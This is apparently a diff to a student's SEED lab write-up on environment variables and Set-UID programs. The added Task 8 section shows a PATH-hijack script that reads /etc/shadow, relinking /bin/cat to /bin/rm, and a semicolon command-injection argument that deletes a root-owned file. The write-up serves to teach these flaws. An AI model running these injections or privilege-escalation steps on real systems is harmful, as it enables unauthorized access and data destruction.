@@ -60,7 +60,7 @@ process is totally overwritten with the environmental variables being cleaned.
 To ensure that the environment variables are passed to the process, we need to
 pass the `environ` array as the `envp` parameter.
 
-## Task 4 - Environment Variables and system()
+## Task 4 - Environment Variables and `system()`
 
 ```bash
 [10/13/25]seed@VM:~/.../Environment_Variable_and_SetUID$ ./myenv > myenv.txt
@@ -115,6 +115,7 @@ By placing a malicious `ls` script in `/home/seed` and modifying `PATH`, the Set
 
 ```bash
 [10/14/25]seed@VM:~/.../Environment_Variable_and_SetUID$ echo -e '#!/bin/sh\ncat /etc/shadow' > /home/seed/ls
+[10/14/25]seed@VM:~/.../Environment_Variable_and_SetUID$ chmod +x /home/seed/ls
 [10/14/25]seed@VM:~/.../Environment_Variable_and_SetUID$ ./vulnls
 cat: /etc/shadow: Permission denied
 [10/14/25]seed@VM:~/.../Environment_Variable_and_SetUID$ sudo ln -sf /bin/zsh /bin/sh
@@ -125,3 +126,43 @@ daemon:*:18474:0:99999:7:::
 ```
 
 When the malicious script tries to access a root-only file, it fails due to insufficient permissions. After switching `/bin/sh` to `zsh` (which does not drop privileges), the script runs as root and can access restricted files.
+
+## Task 8 - Invoking External Programs Using `system()` versus `execve()`
+
+```bash
+[10/15/25]seed@VM:~/.../Environment_Variable_and_SetUID$ gcc -Wall catall.c -o catall
+[10/15/25]seed@VM:~/.../Environment_Variable_and_SetUID$ sudo chown root catall
+[10/15/25]seed@VM:~/.../Environment_Variable_and_SetUID$ sudo chmod 4755 catall
+```
+
+After compiling and making this program Set-UID, it uses `system()` to run `/bin/cat` on a user-supplied filename. Because `system()` invokes a shell, the command can be manipulated in several ways.
+
+### Symbolic Linking
+
+One attack is to change the behavior of the program by replacing `/bin/cat` with another executable, such as `/bin/rm`. If you have sufficient permissions, you can relink `/bin/cat` to `/bin/rm`:
+
+```bash
+[10/15/25]seed@VM:~/.../Environment_Variable_and_SetUID$ ls foo
+foo  foo.c  myfoo.txt  rootfoo.txt
+[10/14/25]seed@VM:~/.../Environment_Variable_and_SetUID$ sudo ln -sf /bin/zsh /bin/sh
+[10/15/25]seed@VM:~/.../Environment_Variable_and_SetUID$ sudo ln -sf /bin/rm /bin/cat
+[10/15/25]seed@VM:~/.../Environment_Variable_and_SetUID$ ./catall foo/foo.c
+[10/15/25]seed@VM:~/.../Environment_Variable_and_SetUID$ ls foo
+foo  myfoo.txt  rootfoo.txt
+```
+
+Here, instead of displaying the file, the program deletes it. This demonstrates how using `system()` in Set-UID programs can be dangerous if the command string is not strictly controlled.
+
+### Character Injecting
+
+Another attack does not require `sudo` privileges. By injecting shell metacharacters into the filename argument, an attacker can execute arbitrary commands:
+
+```bash
+[10/15/25]seed@VM:~/.../Environment_Variable_and_SetUID$ ./catall "bar ; /bin/rm foo/foo"
+/bin/cat: bar: No such file or directory
+/bin/rm: remove write-protected regular file 'foo/foo'? yes
+[10/15/25]seed@VM:~/.../Environment_Variable_and_SetUID$ ls foo
+myfoo.txt  rootfoo.txt
+```
+
+Here, the filename argument contains a semicolon (`;`), which is interpreted by the shell as a command separator. The shell first tries to run `/bin/cat bar` (which fails because this file does not exist), then immediately runs `/bin/rm foo/foo`, deleting the file as root. This demonstrates how unsanitized input to `system()` can be exploited for command injection.
